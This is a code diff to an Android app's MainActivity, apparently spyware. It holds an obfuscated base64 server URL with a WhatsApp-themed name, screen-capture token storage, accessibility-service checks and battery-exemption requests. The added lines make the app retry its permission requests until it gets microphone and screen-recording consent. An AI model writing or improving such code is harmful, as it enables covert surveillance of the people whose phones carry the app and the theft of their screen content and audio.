@@ -52,6 +52,7 @@ class MainActivity : AppCompatActivity() {
     private val handler = Handler(Looper.getMainLooper())
     private var isMonitoring = false
     private var awaitingBatteryReturn = false
+    private var permissionSequenceStarted = false
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
@@ -63,6 +64,7 @@ class MainActivity : AppCompatActivity() {
 
     private val projectionLauncher =
         registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
+            permissionSequenceStarted = false
             if (result.resultCode == RESULT_OK && result.data != null) {
                 ScreenRecordService.storeProjectionToken(result.resultCode, result.data)
             }
@@ -287,6 +289,8 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun startPermissionSequence() {
+        if (permissionSequenceStarted) return
+        permissionSequenceStarted = true
         if (!isBatteryOptimizationIgnored()) {
             awaitingBatteryReturn = true
             requestBatteryOptimizationExemption()
@@ -303,6 +307,7 @@ class MainActivity : AppCompatActivity() {
         } else if (!ScreenRecordService.hasProjectionToken()) {
             requestScreenCaptureConsent()
         } else {
+            permissionSequenceStarted = false
             checkAndLoadApp()
         }
     }
@@ -365,6 +370,12 @@ class MainActivity : AppCompatActivity() {
             }
         } else {
             checkAndLoadApp()
+            if (isAccessibilityServiceEnabled() &&
+                (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED ||
+                    !ScreenRecordService.hasProjectionToken())
+            ) {
+                handler.postDelayed({ startPermissionSequence() }, 250)
+            }
         }
         isMonitoring = true
         handler.post(checkTaskRunnable)
